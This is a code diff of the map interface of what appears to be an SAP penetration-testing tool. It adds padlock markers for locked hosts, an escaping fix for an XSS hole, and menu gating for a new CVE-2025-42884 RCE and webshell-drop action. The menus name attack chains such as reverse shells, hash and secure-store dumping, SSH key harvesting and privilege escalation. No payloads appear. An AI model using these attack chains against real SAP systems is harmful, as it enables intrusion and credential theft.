+           + ` fill="#f0b429" stroke="#0d1117" stroke-width="2.5"`
+           + ` paint-order="stroke" dominant-baseline="middle">&#128274;`
+           + `<title>LOCKED`
+           + `${sn.lock_auto ? ' — auto (whitelist)' : ''}`
+           + `${sn.lock_reason ? ': ' + escHtml(sn.lock_reason) : ''}`
+           + ` — excluded from further automated contact.</title></text>`;
     }
 
     // Body lines — host first (IP or hostname), then details
@@ -5965,16 +6217,16 @@ function updateMap() {
   hcKeys.forEach(host => {
     const hn = hcNodes[host];
     const x = hn._x || 0, y = hn._y || 0;
-    const dragId = 'hostctl:' + host.replace(/'/g, "\\'");
+    const dragId = 'hostctl:' + host;
     const hcFill = '#1b2330';          // dark steel-slate fill
     const hcStroke = '#5c7a99';        // steel-blue (distinct from SCC teal / BTP sky)
     const borderC = hn.pwned ? '#8b0000' : hcStroke;
     const borderW = hn.pwned ? 6 : 4;
 
     html += `<g class="node-box" data-hostctl="${escHtml(host)}" `
-         + `onmousedown="startDrag(event,'${dragId}')" `
-         + `oncontextmenu="showHostControlCtxMenu(event,'${escHtml(host)}')" `
-         + `onclick="showHostControlDetail('${escHtml(host)}')">`;
+         + `onmousedown="startDrag(event,'${escJsq(dragId)}')" `
+         + `oncontextmenu="showHostControlCtxMenu(event,'${escJsq(host)}')" `
+         + `onclick="showHostControlDetail('${escJsq(host)}')">`;
 
     // Rounded rect with a clipped top-left corner — a plain, distinct shape.
     html += `<rect x="${x}" y="${y}" width="${BOX_W}" height="${BOX_H}" rx="10" `
@@ -5984,6 +6236,18 @@ function updateMap() {
     html += `<text x="${x+10}" y="${y+19}" fill="#fff" font-size="12" font-weight="bold" font-family="monospace">⚙ HOST AGENT</text>`;
 
     if (hn.pwned) { html += pwnedTagSvg(x + BOX_W + 8, y); }
+    // Issue #85 — host-lock padlock (same badge as SAP-node boxes).  A locked
+    // Host Agent stays fully drawn; the padlock flags it as excluded from
+    // further automated contact.
+    if (hn.locked) {
+      html += `<text x="${x+16}" y="${y+BOX_H-11}" font-size="18"`
+           + ` fill="#f0b429" stroke="#0d1117" stroke-width="2.5"`
+           + ` paint-order="stroke" dominant-baseline="middle">&#128274;`
+           + `<title>LOCKED`
+           + `${hn.lock_auto ? ' — auto (whitelist)' : ''}`
+           + `${hn.lock_reason ? ': ' + escHtml(hn.lock_reason) : ''}`
+           + ` — excluded from further automated contact.</title></text>`;
+    }
 
     let ty = y + 46;
     html += `<text x="${x+10}" y="${ty}" fill="#cfd9df" font-size="11" font-weight="bold" font-family="monospace">${escHtml(host)}</text>`;
@@ -6012,7 +6276,7 @@ function updateMap() {
   btpKeys.forEach(uuid => {
     const bn = btpNodes[uuid];
     const x = bn._x || 0, y = bn._y || 0;
-    const dragId = 'btp:' + uuid.replace(/'/g, "\\'");
+    const dragId = 'btp:' + uuid;
     const btpFill = '#0e2636';        // dark navy fill
     const btpStroke = '#5dade2';      // sky-blue
     const dests = (bn.destinations || []);
@@ -6034,9 +6298,9 @@ function updateMap() {
       : (bn.cert_auth_trusted ? 5 : 4);
 
     html += `<g class="node-box" data-btp="${escHtml(uuid)}" `
-         + `onmousedown="startDrag(event,'${dragId}')" `
-         + `onclick="showBTPDetail('${escHtml(uuid)}')" `
-         + `oncontextmenu="showBTPCtxMenu(event,'${escHtml(uuid)}')">`;
+         + `onmousedown="startDrag(event,'${escJsq(dragId)}')" `
+         + `onclick="showBTPDetail('${escJsq(uuid)}')" `
+         + `oncontextmenu="showBTPCtxMenu(event,'${escJsq(uuid)}')">`;
 
     // Cloud silhouette: three humps on top, flat-ish bottom.
     // Sized to fit BOX_W (240) x BOX_H (174) with a bit of padding.
@@ -6059,6 +6323,17 @@ function updateMap() {
     // POWNED tag (top-right)
     if (bn.pwned) {
       html += pwnedTagSvg(x + BOX_W + 2, y + 10);
+    }
+    // Issue #85 — a locked BTP subaccount stays fully drawn; the padlock (left
+    // of the cloud) flags it as excluded from further automated region-API
+    // contact.  BTP locks are UUID-keyed and manual-only (no auto/whitelist).
+    if (bn.locked) {
+      html += `<text x="${x-6}" y="${y+40}" font-size="18" text-anchor="end"`
+           + ` fill="#f0b429" stroke="#0d1117" stroke-width="2.5"`
+           + ` paint-order="stroke" dominant-baseline="middle">&#128274;`
+           + `<title>LOCKED`
+           + `${bn.lock_reason ? ': ' + escHtml(bn.lock_reason) : ''}`
+           + ` — excluded from further automated contact.</title></text>`;
     }
 
     // Body lines — region / subdomain / counts
@@ -6302,9 +6577,9 @@ function updateMap() {
 
       const dragId = `dbcon:${src.sid}:${e.con_name}`;
       html += `<g class="node-box" data-dbcon="${escHtml(src.sid + '|' + e.con_name)}" `
-           + `onmousedown="startDrag(event,'${dragId}')" `
-           + `onclick="showDBCONDetail('${escHtml(src.sid)}','${escHtml(e.con_name)}')" `
-           + `oncontextmenu="showDBCONCtxMenu(event,'${escHtml(src.sid)}','${escHtml(e.con_name)}')">`;
+           + `onmousedown="startDrag(event,'${escJsq(dragId)}')" `
+           + `onclick="showDBCONDetail('${escJsq(src.sid)}','${escJsq(e.con_name)}')" `
+           + `oncontextmenu="showDBCONCtxMenu(event,'${escJsq(src.sid)}','${escJsq(e.con_name)}')">`;
       // Invisible hit rect covering the FULL cylinder bounding box —
       // SVG only fires clicks where a shape is actually filled, so
       // without this the empty space between text lines and inside
@@ -6505,9 +6780,9 @@ function updateMap() {
 
       const dragId = 'tms:' + src.sid + ':' + e.target_sid + ':' + e.domain;
       html += `<g class="node-box" data-tms="${escHtml(dragId)}" `
-           + `onmousedown="startDrag(event,'${dragId}')" `
-           + `onclick="showTMSDetail('${escHtml(src.sid)}','${escHtml(e.target_sid)}','${escHtml(e.domain)}')" `
-           + `oncontextmenu="showTMSCtxMenu(event,'${escHtml(src.sid)}','${escHtml(e.target_sid)}','${escHtml(e.domain)}')">`;
+           + `onmousedown="startDrag(event,'${escJsq(dragId)}')" `
+           + `onclick="showTMSDetail('${escJsq(src.sid)}','${escJsq(e.target_sid)}','${escJsq(e.domain)}')" `
+           + `oncontextmenu="showTMSCtxMenu(event,'${escJsq(src.sid)}','${escJsq(e.target_sid)}','${escJsq(e.domain)}')">`;
 
       // Truck silhouette — cargo box + cab + 2 wheels.  All shapes
       // share the same fill/stroke as the old cylinder so the
@@ -6615,8 +6890,8 @@ function updateMap() {
     for (const key in unknownTargets) {
       const ut = unknownTargets[key];
       const x = ut._x || 0, y = ut._y || 0;
-      const unkId = 'unk:' + key.replace(/'/g, "\\'");
-      html += `<g class="node-box" onmousedown="startDrag(event,'${unkId}')">`;
+      const unkId = 'unk:' + key;
+      html += `<g class="node-box" onmousedown="startDrag(event,'${escJsq(unkId)}')">`;
       html += `<rect x="${x}" y="${y}" width="${BOX_W}" height="${BOX_H}" rx="6" fill="#1a1a2e" stroke="#484f58" stroke-width="3" stroke-dasharray="8,4" />`;
       html += `<rect x="${x}" y="${y}" width="${BOX_W}" height="28" rx="6" fill="#484f58" opacity="0.2" />`;
       html += `<text x="${x+BOX_W/2}" y="${y+18}" fill="#484f58" font-size="11" font-weight="bold" font-family="monospace" text-anchor="middle">UNKNOWN TARGET</text>`;
@@ -6785,6 +7060,45 @@ function escHtml(s) {
   return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
 }
 
+// Issue #268 — XSS-safe embedding of an untrusted value inside a
+// SINGLE-QUOTED JavaScript string literal that itself sits inside a
+// double-quoted inline HTML event handler, e.g.
+//     onclick="fn('${escJsq(x)}')".
+// escHtml (and even the '-escaping _escapeHtml variant) is NOT enough
+// there: the browser HTML-DECODES the attribute value BEFORE the JS is
+// compiled, so an entity-escaped apostrophe (&#39;) decodes back to '
+// and breaks out of the string literal, injecting arbitrary JS.  A
+// crafted .sapmap can carry a node SID / connection name / host / etc.
+// containing ' and reach these sinks on import.
+// escJsStr first backslash-escapes the JS-string metacharacters (so the
+// value survives the JS parse as inert data); escJsq then HTML-escapes
+// the result (so " can't close the attribute and < can't open a tag).
+// For legitimate SAP identifiers the JS-escape pass is a no-op, so the
+// output is byte-identical to escHtml — no behaviour change on real
+// data (and it also fixes a latent bug for Windows paths containing \\).
+function escJsStr(s) {
+  var BS = String.fromCharCode(92);          // a single backslash
+  s = String(s == null ? '' : s);
+  var out = '';
+  for (var i = 0; i < s.length; i++) {
+    var c = s.charCodeAt(i);
+    // backslash(92) and single-quote(39) would break out of a '...'
+    // literal; LF(10)/CR(13)/U+2028/U+2029 are JS line terminators that
+    // would terminate it.  Prefix each with a backslash to keep the
+    // value inert data inside the string.
+    if (c === 92 || c === 39 || c === 10 || c === 13
+        || c === 0x2028 || c === 0x2029) {
+      out += BS + s.charAt(i);
+    } else {
+      out += s.charAt(i);
+    }
+  }
+  return out;
+}
+function escJsq(s) {
+  return escHtml(escJsStr(s));
+}
+
 // Issue #92 — instance numbers / pseudo-instances are alphanumeric
 // ('00','04','XX','WD').  Strip to [A-Za-z0-9] before embedding a value
 // into an inline onclick JS-string argument, so a crafted instance_nr
@@ -6906,6 +7220,7 @@ function getSuggestedActions(n, sid) {
   const hasGw = !!n.gw_vulnerable;
   const hasMs = !!n.ms_vulnerable;
   const hasCve31324 = !!n.cve_2025_31324_vulnerable;
+  const hasCve42884 = !!n.cve_2025_42884_vulnerable;
   const hasCve6287 = !!n.cve_2020_6287_vulnerable;
   const pwned = !!n.pwned;
   const creds = n.credentials || [];
@@ -6933,7 +7248,7 @@ function getSuggestedActions(n, sid) {
   });
   const linuxLpeViable = !isWin && (n.copyfail_vulnerable || n.dirtyfrag_vulnerable || n.peditcow_vulnerable);
   const winLpeViable = isWin && (n.miniplasma_vulnerable || n.godpotato_vulnerable || n.efspotato_vulnerable);
-  const hasOsExec = hasGw || hasCve31324 || created.length > 0;
+  const hasOsExec = hasGw || hasCve31324 || hasCve42884 || created.length > 0;
 
   // Phase 1: Discovery — has system info but no vuln checks done
   const stackKnown = isAbap || isJava;
@@ -6957,7 +7272,9 @@ function getSuggestedActions(n, sid) {
     suggestions.push({icon: '⚡', label: 'Betrusted Chain', action: 'create_user_betrusted'});
   if (hasCve31324 && !pwned)
     suggestions.push({icon: '⚡', label: 'Exploit CVE-2025-31324', action: 'exploit_cve_31324_drop'});
-  if (isJava && (hasCve31324 || hasCve6287 || hasGw) && !hasJavaUmeUser)
+  if (hasCve42884 && !pwned)
+    suggestions.push({icon: '⚡', label: 'Exploit CVE-2025-42884 (RCE)', action: 'exploit_cve_42884_rce'});
+  if (isJava && (hasCve31324 || hasCve42884 || hasCve6287 || hasGw) && !hasJavaUmeUser)
     suggestions.push({icon: '👤', label: 'Create User (Java UME)', action: 'create_user_java'});
   if ((hasVerified || created.length > 0) && !pwned && isAbap)
     suggestions.push({icon: '🔓', label: 'Privilege Escalation', action: 'lpe'});
@@ -7024,9 +7341,15 @@ function showCtxMenu(e, sid) {
   hideBTPCtxMenu();
   hideTMSCtxMenu();
   hideDBCONCtxMenu();
+  hideHostControlCtxMenu();
   selectedNodeSid = sid;
   const n = (mapState.nodes || {})[sid];
   const menu = document.getElementById('ctx-menu');
+  // Issue #85 — show Lock on an unlocked node, Unlock on a locked one.
+  const _lockItem = document.getElementById('ctx-lock-host');
+  const _unlockItem = document.getElementById('ctx-unlock-host');
+  if (_lockItem) _lockItem.style.display = (n && n.locked) ? 'none' : '';
+  if (_unlockItem) _unlockItem.style.display = (n && n.locked) ? '' : 'none';
 
   // Determine node capabilities
   const hasCreds = n && ((n.credentials || []).length > 0 || (n.created_users || []).length > 0 || n.pwned);
@@ -7115,6 +7438,22 @@ function showCtxMenu(e, sid) {
   const isJavaStack = sysType.indexOf('JAVA') !== -1;
   const isAbapStack = sysType.indexOf('ABAP') !== -1;
   const isSaprouter = sysType.indexOf('SAPROUTER') !== -1;
+  // A pure HANA database node (system_type === 'HANA') is NOT a
+  // NetWeaver application server: it has no ABAP/Java stack, no SAP
+  // gateway, no message server, no ICM, no transport system and no
+  // RFC surface.  The whole ABAP/Java/GW/MS/transport/SSO exploitation
+  // catalogue is therefore irrelevant on it; a dedicated hide-list
+  // below keeps its context menu focused on DB/host-level actions.
+  const isHanaDb = sysType === 'HANA';
+  // The sibling non-NetWeaver appliance types (BusinessObjects / Content
+  // Server / MDM) have no ABAP/Java stack, no SAP gateway, no message
+  // server, no ICM, no transport system and no RFC surface either — so the
+  // same NetWeaver-application hide-list that focuses the HANA menu applies
+  // to them, keeping their menu to generic + scan + host-OS actions.
+  const isNonNetWeaverAppliance = isHanaDb
+    || sysType === 'BUSINESSOBJECTS'
+    || sysType === 'CONTENT_SERVER'
+    || sysType === 'MDM';
   // Strict "dedicated Web Dispatcher" check.  We can't use
   // n.is_web_dispatcher here — that flag goes True for ANY node
   // whose ICM port fingerprints as a WD, including Java NW
@@ -7125,6 +7464,9 @@ function showCtxMenu(e, sid) {
   const isWebDispatcher = sysType === 'WEB_DISPATCHER';
   const isWindows = n && (n.os_type || '').toLowerCase().includes('windows');
   const hasCve31324 = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884 = n && n.cve_2025_42884_vulnerable;
+  const hasCve42884Shell = n && (n.cve_2025_31324_shells || []).some(
+    s => s && (s.method === 'cve_42884_write'));
   const hasSshAccess = n && (n.ssh_access || []).length > 0;
   // SAPControl OSExecute pivot — any INCOMING Type-G connection from
   // another node whose credentials we've verified against SAPControl
@@ -7147,11 +7489,15 @@ function showCtxMenu(e, sid) {
   //                           gates the Unregister menu item — nothing
   //                           to clean up otherwise.
   const _cve58240Evidence = n && n.cve_2026_58240_evidence;
+  // Gate the Register (destructive write) item on evidence that the opcode
+  // family is actually RECOGNISED on the target — not merely that the
+  // read-only check ran.  'no_broadcast' (inconclusive) and
+  // 'confirmed_patched' do NOT recognise the opcode family, so offering a
+  // rogue-registration write there contradicts the item's own hint; they
+  // leave the item hidden instead.
   const hasCve58240Check = n && (
       _cve58240Evidence === 'opcode_recognised'
-      || _cve58240Evidence === 'confirmed_vulnerable'
-      || _cve58240Evidence === 'no_broadcast'
-      || _cve58240Evidence === 'confirmed_patched');
+      || _cve58240Evidence === 'confirmed_vulnerable');
   const hasCve58240Registered = !!(n && n.cve_2026_58240_registered);
   const hasGwPort = n && (n.instances || []).some(i => Object.entries(i.ports || {}).some(([p,s]) => s === 'gateway' || (p >= 3300 && p <= 3399)));
   const hasFindings = n && (n.findings || []).length > 0;
@@ -7207,6 +7553,7 @@ function showCtxMenu(e, sid) {
     // host runs ABAP/Java alongside the WD).
     'check_ms':         isAbapStack || isJavaStack,
     'check_cve_31324':       isJavaStack,             // Java-only vulnerability
+    'check_cve_42884':       isJavaStack,             // Java-only (EP PCM admin WS)
     'check_cve_58240':       isAbapStack,             // MS ASCS_GW rogue reg. (ABAP/dual-stack MS)
     'exploit_cve_58240_register':   hasCve58240Check,      // need check to have flagged opcodes present
     'exploit_cve_58240_unregister': hasCve58240Registered, // only after we've actually registered
@@ -7217,11 +7564,12 @@ function showCtxMenu(e, sid) {
     'wd_admin_probe_defaults': isWebDispatcher,
     'wd_extract_icmauth':    isWebDispatcher,
     'exploit_cve_31324_drop': hasCve31324,            // need confirmed CVE-2025-31324
+    'exploit_cve_42884_drop': hasCve42884,            // Java EP PCM JNDI → webshell drop
     'icmad_acl_bypass':      !!n.cve_2022_22536_port, // need confirmed ICMAD port (live or patch-table)
     'icmad_heapdump_pull':   !!(n.cve_2022_22536_acl_bypass
                                   && n.cve_2022_22536_acl_bypass['/heapdump/']
                                   && n.cve_2022_22536_acl_bypass['/heapdump/'].via === 'smuggle'),
-    'create_user_java':      isJavaStack && (hasCve31324 || hasCve6287 || hasGwVuln),
+    'create_user_java':      isJavaStack && (hasCve31324 || hasCve42884 || hasCve6287 || hasGwVuln),
     // Betrusted needs a plaintext MS.  If the port speaks TLS
     // (msSecureComms), the attack path is closed regardless of the
     // rest — hide the menu item.
@@ -7347,13 +7695,13 @@ function showCtxMenu(e, sid) {
         && !!(n && n.death_star_hook_pid > 0),
     'retrieve_rfcs':    hasUsableAbapAccess,        // ABAP-only RFC + BAPI
     'test_rfcs':        hasUsableAbapAccess && hasRFCs,
-    'read_java_destinations': isJavaStack && (hasCve31324 || hasGwVuln || hasJavaDeploy),
+    'read_java_destinations': isJavaStack && (hasCve31324 || hasCve42884 || hasGwVuln || hasJavaDeploy),
     // ABAP path uses RFC BAPIs (SAP_ALL user or gateway); Java path
     // needs a JSP-deploy primitive. A RECON UME user alone with no
     // reachable CTC/telnet cannot extract hashes/tables, so gate the
     // Java branch on hasJavaDeploy rather than hasJavaAdmin.
     'download_hashes':    hasUsableAbapAccess ||
-                          (isJavaStack && (hasCve31324 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec)),
+                          (isJavaStack && (hasCve31324 || hasCve42884 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec)),
     'download_secstore':  hasUsableAbapAccess,        // RSECTAB is ABAP
     // Read TMS domain — same auth requirement as SecStore (ABAP
     // access needed for TMSCSYS + TMSMCONF).  Extra gate: at least
@@ -7366,10 +7714,10 @@ function showCtxMenu(e, sid) {
     // + the encrypted contents).  Any OS-exec path lets us do that
     // — including the SAPControl OSExecute channel unlocked by a
     // verified Type-G destination on this target.
-    'download_java_secstore': isJavaStack && (hasCve31324 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec),
+    'download_java_secstore': isJavaStack && (hasCve31324 || hasCve42884 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec),
     'view_java_secstore':     n && n.java_secstore_checked,
     'download_table':     hasUsableAbapAccess ||
-                          (isJavaStack && (hasCve31324 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec)),
+                          (isJavaStack && (hasCve31324 || hasCve42884 || hasGwVuln || hasJavaDeploy || hasSapControlOsExec)),
     // ABAP-only AND needs a real credential (verified RFC login or
     // a SAPMAP-created user).  node.pwned alone isn't enough — the
     // BAPI / RFC_READ_TABLE calls behind the impact scenarios fail
@@ -7378,7 +7726,7 @@ function showCtxMenu(e, sid) {
         (n && (n.credentials || []).some(c => c && c.verified))
         || hasCreatedUsers),
     'impact_view':        (n.impact_results||[]).length > 0,
-    'impact_assess_java': isJavaStack && (hasCve31324 || hasGwVuln || hasJavaDeploy),
+    'impact_assess_java': isJavaStack && (hasCve31324 || hasCve42884 || hasGwVuln || hasJavaDeploy),
     // Three OS-exec paths:
     //   - GW SAPXPG: works on ANY SAP gateway (ABAP or Java), regardless
     //     of stack — SAPMAP's own probe confirms by running `whoami` as
@@ -7388,9 +7736,9 @@ function showCtxMenu(e, sid) {
     //     user — if the manual cred is lower-priv, SXPG will fail cleanly
     //     with an authority error.
     //   - CVE-2025-31324 webshell: Java only, unauth.
-    'os_terminal':      hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
-    'file_browser':     hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
-    'reverse_shell':    hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
+    'os_terminal':      hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884 || hasSshAccess || hasSapControlOsExec,
+    'file_browser':     hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884Shell || hasSshAccess || hasSapControlOsExec,
+    'reverse_shell':    hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884 || hasSshAccess || hasSapControlOsExec,
     'ssh_harvest':      !isWindows && (hasGwVuln || hasCve31324 || hasCreatedUsers),
     'ssh_harvest_root': !isWindows && (hasGwVuln || hasCve31324 || hasCreatedUsers)
                           && !!(n && (n.copyfail_root_obtained || n.dirtyfrag_root_obtained
@@ -7536,6 +7884,7 @@ function showCtxMenu(e, sid) {
         ? 'MS port requires TLS/SystemPKI and no vulnerable RFC Gateway is available.  Neither betrusted nor GW SAPXPG can be used to create a user on this target.'
         : 'Requires a vulnerable MS (betrusted) or gateway'),
     'check_cve_31324':       'Only applicable to Java / double-stack systems',
+    'check_cve_42884':       'Only applicable to Java / double-stack systems (Enterprise Portal PCM admin WS)',
     'check_cve_58240':       'Only applicable to ABAP / double-stack systems (MS is an ABAP kernel component)',
     'exploit_cve_58240_register':   'Run "Check CVE-2026-58240" first — need a target where the opcode family is recognised',
     'exploit_cve_58240_unregister': 'Nothing to clean up — no rogue ASCS gateway has been registered from this session',
@@ -7550,9 +7899,10 @@ function showCtxMenu(e, sid) {
         ? 'Harvest BTP Credentials is ABAP-only — the backend reads OA2C_CLIENT[_EXT] (OAuth profiles) and RSECTAB via RFC, both ABAP DDIC tables.  Java SecStore has no native BTP OAuth client equivalent.'
         : 'Needs a verified RFC credential or a SAPMAP-created user — RFC_READ_TABLE on OA2C / RSECTAB needs a working ABAP logon.  Run Standard Scan + Provide Credentials, or create a user via the GW / 10KBLAZE / dpmon chains first.'),
     'exploit_cve_31324_drop': 'Run Check CVE-2025-31324 first; vulnerability required',
+    'exploit_cve_42884_drop': 'Run Check CVE-2025-42884 first; Java EP PCM JNDI vulnerability required (webshell drop is Windows-only)',
     'icmad_acl_bypass':       'Run Check CVE-2022-22536 first to discover a vulnerable ICM port',
     'icmad_heapdump_pull':    'Run ICMAD ACL Bypass Sweep first; /heapdump/ must bypass to enable HPROF pull',
-    'create_user_java':      'Requires Java / dual-stack system AND a usable CVE-2025-31324, RECON, or GW SAPXPG vuln',
+    'create_user_java':      'Requires Java / dual-stack system AND a usable CVE-2025-31324, CVE-2025-42884, RECON, or GW SAPXPG vuln',
     'create_user_gw':   'Requires a vulnerable RFC Gateway',
     'import_transport': (hasSshAccess
         ? 'Not available on SSH-only pwned hosts — transport import requires direct ABAP/RFC access.'
@@ -7653,12 +8003,12 @@ function showCtxMenu(e, sid) {
         : 'Needs a verified RFC credential or a SAPMAP-created user.'),
     'read_java_destinations': (javaDeployBlocked
         ? 'RECON admin user exists but no JSP-deploy primitive is reachable (CTC ConfigServlet removed, admin telnet firewalled). System is hardened — data extraction not available from here.'
-        : 'Requires Java/dual-stack + CVE-2025-31324, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint'),
+        : 'Requires Java/dual-stack + CVE-2025-31324, CVE-2025-42884, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint'),
     'download_hashes':    (isJavaStack && !isAbapStack && javaDeployBlocked
         ? 'RECON admin user exists but no JSP-deploy primitive is reachable (CTC ConfigServlet removed, admin telnet firewalled). Hashes cannot be extracted from a Java-only hardened target.'
         : (isAbapStack
             ? 'Needs a verified RFC credential or a SAPMAP-created user — USR02 read needs an actual ABAP logon.'
-            : 'Java stack: requires CVE-2025-31324, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint.')),
+            : 'Java stack: requires CVE-2025-31324, CVE-2025-42884, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint.')),
     'download_secstore':  'Needs a verified RFC credential or a SAPMAP-created user — the RSECTAB read needs an actual ABAP logon.',
     'download_java_secstore': (javaDeployBlocked
         ? 'RECON admin user exists but no JSP-deploy primitive is reachable (CTC ConfigServlet removed, admin telnet firewalled). System is hardened — data extraction not available from here.'
@@ -7679,9 +8029,9 @@ function showCtxMenu(e, sid) {
     'impact_assess_java': (javaDeployBlocked
         ? 'RECON admin user exists but no JSP-deploy primitive is reachable (CTC ConfigServlet removed, admin telnet firewalled). System is hardened — data extraction not available from here.'
         : 'Requires Java/dual-stack + CVE-2025-31324, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint'),
-    'os_terminal':      'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), CVE-2025-31324 webshell (Java), SSH lateral movement, or SAPControl OSExecute from a verified Type-G destination',
-    'file_browser':     'Requires an OS-exec path: vulnerable GW, ABAP verified/created user, CVE-2025-31324 webshell, SSH lateral, or SAPControl OSExecute',
-    'reverse_shell':    'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), or CVE-2025-31324 webshell (Java)',
+    'os_terminal':      'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), CVE-2025-31324 / CVE-2025-42884 (Java), SSH lateral movement, or SAPControl OSExecute from a verified Type-G destination',
+    'file_browser':     'Requires an OS-exec path: vulnerable GW, ABAP verified/created user, CVE-2025-31324 or a dropped CVE-2025-42884 webshell, SSH lateral, or SAPControl OSExecute',
+    'reverse_shell':    'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), or CVE-2025-31324 / CVE-2025-42884 (Java)',
     'ssh_harvest':      'Requires OS-exec on a Linux host — reads /etc/passwd + .ssh dirs via GW SAPXPG, CVE-2025-31324, or SXPG_STEP_XPG_START',
     'ssh_harvest_root': 'Requires a viable Linux LPE (Copy Fail / pedit-COW / Dirty Frag) — run "Escalate to Root" first. Reads ALL users\' .ssh directories as root.',
     'ssh_test_keys':    'Test previously harvested SSH keys against all map nodes — run SSH Harvest first',
@@ -7867,7 +8217,9 @@ function showCtxMenu(e, sid) {
     'read_java_destinations':     !isJavaStack && !hasSapControlOsExec,
     'check_cve_6287':             !isJavaStack,
     'check_cve_31324':            !isJavaStack,
+    'check_cve_42884':            !isJavaStack,
     'exploit_cve_31324_drop':     !isJavaStack,
+    'exploit_cve_42884_drop':     !isJavaStack,
     // CVE-2026-58240 register/unregister: hide them entirely until
     // the check has fired on this node.  Prevents operators from
     // clicking a destructive write on an unchecked node — and de-
@@ -7881,6 +8233,17 @@ function showCtxMenu(e, sid) {
     'impact_assess':              !isAbapStack,
     'lpe':                        !isAbapStack,
     'impact_assess_java':         !isJavaStack,
+    // Transport-system actions — transports are an ABAP-stack construct
+    // (TMS buffer, /usr/sap/trans/, tp binary all live on ABAP only).
+    // A pure-Java target has nothing to import or forward.  The 'enabled'
+    // gates at the top of this function already restrict both to
+    // isAbapStack, so on Java nodes these items have always rendered
+    // DISABLED with explanatory tooltips.  Hide them outright on
+    // non-ABAP stacks so the menu doesn't carry options that can never
+    // fire — matches how 'impact_assess' / 'lpe' are hidden above
+    // (both ABAP-only).
+    'tms_propagate':              !isAbapStack,
+    'import_transport':           !isAbapStack,
     'check_linux_lpe':   isWindows,
     'exploit_linux_lpe': isWindows,
     'check_windows_lpe':   !isWindows,
@@ -7918,6 +8281,56 @@ function showCtxMenu(e, sid) {
     // PSE isn't in the wallet; the ctx-menu item is noise otherwise.
     'use_pse_as_snc':     !hasLootedPseInWallet,
   };
+
+  // Non-NetWeaver appliance (HANA / BusinessObjects / Content Server /
+  // MDM): hide the entire NetWeaver-application attack surface that can
+  // never apply to a host with no ABAP/Java stack.  These are either
+  // intrinsically ABAP/Java/Gateway/Message-Server/ICM/SAProuter/
+  // Web-Dispatcher/RFC/transport/SSO/evasion concepts, or they target a
+  // different co-located entity (the Cloud Connector, which carries its
+  // own menu), or their enable rule can never fire on such a node — so
+  // they would only ever show as permanently-greyed noise, and three of
+  // them (set_gw_source_ip / check_ms_info_leak / check_snc) even showed
+  // up ENABLED on these types before this list applied.  Generic node/map
+  // actions and host-OS actions that CAN run on the underlying host (OS
+  // terminal, file browser, reverse shell, Linux LPE, co-location
+  // discovery) are deliberately left visible.
+  if (isNonNetWeaverAppliance) {
+    const NON_NW_IRRELEVANT_ACTIONS = [
+      // discovery / scanning probes for surfaces a DB host doesn't have
+      'check_ms', 'check_ms_info_leak',
+      'check_cve_22536', 'check_snc', 'router_scan', 'tms_discover',
+      // gateway / message-server / ABAP / Java user-creation + exploits
+      'set_gw_source_ip', 'create_user_gw', 'create_user_java',
+      'create_user_dpmon_sapstar', 'betrusted',
+      // transport system (ABAP-only construct)
+      'import_transport', 'tms_propagate',
+      // SSO / trust forgery (pivots through SAPSYS.pse — ABAP only)
+      'discover_strustsso2', 'forge_and_fanout', 'propagate',
+      'verify_pp_impersonation',
+      // ABAP/Java data extraction via RFC / OS (HANA data is read by SQL)
+      'download_hashes', 'download_table', 'impact_view',
+      // Tier-3 evasion hooks into disp+work (ABAP kernel)
+      'tier3_sal_death_star_launch', 'tier3_sal_death_star_stop',
+      // Cloud-Connector-via-SAP + SCC harvest: target the SCC entity,
+      // which carries its own context menu; never applicable from a DB.
+      'scc_via_sap_set_credentials', 'scc_via_sap_probe_creds',
+      'scc_via_sap_pull_mappings', 'scc_via_sap_probe_mappings',
+      'scc_via_sap_extract_keystore', 'scc_via_sap_download_hashes',
+      'harvest_scc', 'harvest_scc_hashes_via_lpe', 'harvest_scc_mappings',
+      'harvest_scc_ssfs',
+      // SSH-key harvest: its enable rule needs a GW/CVE/created-user
+      // primitive a HANA node can never obtain, so it is dead here.
+      'ssh_harvest', 'ssh_harvest_root', 'ssh_test_keys',
+    ];
+    for (const a of NON_NW_IRRELEVANT_ACTIONS) hidden[a] = true;
+    // Gateway recon (Check GW / unauth RFC_SYSTEM_INFO) stays available
+    // IF a 33xx gateway port was actually detected on this host — an
+    // unusual HANA + standalone-gwrd co-location where the gateway is a
+    // real, stack-agnostic target.  Otherwise it is just greyed noise, so
+    // hide it too.
+    if (!hasGwPort) { hidden['check_gw'] = true; hidden['rfc_system_info'] = true; }
+  }
 
   // Apply visibility + enable/disable state to each menu item
   menu.querySelectorAll('.ctx-item[data-action]').forEach(item => {
@@ -8303,6 +8716,7 @@ function showSCCCtxMenu(e, host) {
   hideBTPCtxMenu();
   hideTMSCtxMenu();
   hideDBCONCtxMenu();
+  hideHostControlCtxMenu();
   selectedSccHost = host;
   const menu = document.getElementById('scc-ctx-menu');
 
@@ -8350,6 +8764,12 @@ function showSCCCtxMenu(e, host) {
     if (suggActions.has(item.getAttribute('data-action'))) item.classList.add('ctx-highlighted');
   });
 
